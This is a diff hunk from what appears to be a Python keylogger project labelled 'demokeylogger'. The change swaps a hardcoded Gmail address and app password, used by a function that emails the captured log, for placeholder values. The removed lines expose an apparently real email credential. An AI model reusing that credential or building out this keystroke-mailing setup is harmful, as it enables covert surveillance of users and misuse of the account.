@@ -6,9 +6,9 @@ from threading import Timer
 log = ""
 
 #CONFIGURAÇÕES DE E-MAIL 
-EMAIL_ORIGEM = "demokeylogger0@gmail.com"
-EMAIL_DESTINO= "demokeylogger0@gmail.com"
-SENHA_EMAIL = "wxee vdxg lkws lbyi"
+EMAIL_ORIGEM = "email_de_teste"
+EMAIL_DESTINO = "email_de_teste"
+SENHA_EMAIL = "senha_de_aplicativo"
 
 def enviar_email():
     global log 
